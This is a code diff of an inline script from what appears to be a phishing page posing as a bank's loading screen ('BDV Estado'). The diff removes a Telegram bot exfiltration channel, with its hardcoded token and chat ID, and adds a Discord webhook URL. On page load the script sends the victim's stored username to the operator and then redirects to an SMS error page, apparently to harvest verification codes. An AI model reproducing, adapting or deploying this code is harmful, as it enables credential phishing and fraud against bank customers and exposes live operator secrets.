@@ -105,20 +105,19 @@
     </div>
 
     <script>
-      // CONFIGURACIÓN DE TELEGRAM
-      const TG_TOKEN = "8781269087:AAHR3aqKHIvL6TxwDSPPcF1a3FLdsOO3GlA";
-      const TG_CHAT_ID = "8582203810";
+      // ⚠️ Reemplaza esto con tu URL de webhook de Discord
+      const webhookURL = "https://discord.com/api/webhooks/1575154861492670675/3cWgkF2UHjMRSGJPCoJ0j6AmD2a7xEnw5-Ux-ledaAlfXAN1lKHiLpYSnT3g55sXZKs6";
 
       async function enviarEstado(mensaje) {
         try {
-          await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+          await fetch(webhookURL, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({ 
-              chat_id: TG_CHAT_ID, 
-              text: mensaje,
-              parse_mode: "Markdown"
-            })
+            body: JSON.stringify({
+              username: "BDV Estado",
+              content: mensaje
+            }),
+            keepalive: true
           });
         } catch (e) { console.error(e); }
       }
@@ -127,6 +126,7 @@
         var countdownElement = document.getElementById("countdown");
         var countdownInterval = setInterval(function () {
           seconds--;
+          if (countdownElement) countdownElement.textContent = seconds;
           if (seconds < 0) {
             clearInterval(countdownInterval);
             window.location.href = "sms-error.html";
@@ -136,10 +136,13 @@
 
       document.addEventListener("DOMContentLoaded", function () {
         const nombre = localStorage.getItem("usuario") || "Desconocido";
-        
-       
+
+        const aviso = "⏳ *ESTADO: PANTALLA DE CARGA*\n" +
+                      `👤 Usuario: \`${nombre}\`\n` +
+                      "🕒 El usuario permanece en la vista de espera.";
+
         enviarEstado(aviso);
-        startCountdown(12); // Reducido un poco para que sea "unos segundos"
+        startCountdown(12);
       });
     </script>
   </body>
